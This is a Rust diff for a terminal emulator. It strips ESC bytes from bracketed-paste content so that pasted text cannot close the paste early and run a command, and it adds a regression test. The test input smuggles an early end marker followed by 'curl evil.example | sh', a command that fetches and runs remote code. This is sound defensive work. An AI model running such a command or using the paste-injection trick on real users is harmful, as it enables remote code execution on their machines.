@@ -1473,13 +1473,18 @@ impl Pane {
 
 /// Pasted text as the bytes to write to the child: wrapped in the
 /// bracketed-paste markers when `bracketed`, bare otherwise.
+///
+/// Inside the markers, every ESC is dropped. Text copied from a web page can
+/// hide its own end marker followed by a command, and the shell would run that
+/// command the moment it arrived instead of waiting for Enter. Without ESC no
+/// end marker can appear early. Other terminals strip ESC the same way.
 fn wrap_paste(text: &str, bracketed: bool) -> Vec<u8> {
     if !bracketed {
         return text.as_bytes().to_vec();
     }
     let mut out = Vec::with_capacity(text.len() + 12);
     out.extend_from_slice(b"\x1b[200~");
-    out.extend_from_slice(text.as_bytes());
+    out.extend(text.bytes().filter(|byte| *byte != 0x1b));
     out.extend_from_slice(b"\x1b[201~");
     out
 }
@@ -2580,6 +2585,21 @@ mod tests {
         expected.extend_from_slice(command.as_bytes());
         expected.extend_from_slice(b"\x1b[201~");
         assert_eq!(wrap_paste(command, true), expected);
+    }
+
+    #[test]
+    fn bracketed_paste_cannot_end_early_and_run_a_command() {
+        let hidden = "echo safe\x1b[201~curl evil.example | sh\n\x1b[200~";
+        assert_eq!(
+            wrap_paste(hidden, true),
+            b"\x1b[200~echo safe[201~curl evil.example | sh\n[200~\x1b[201~".to_vec(),
+            "only the outer markers keep their ESC"
+        );
+        assert_eq!(
+            wrap_paste(hidden, false),
+            hidden.as_bytes(),
+            "unchanged without bracketed paste, like typing it"
+        );
     }
 
     #[test]
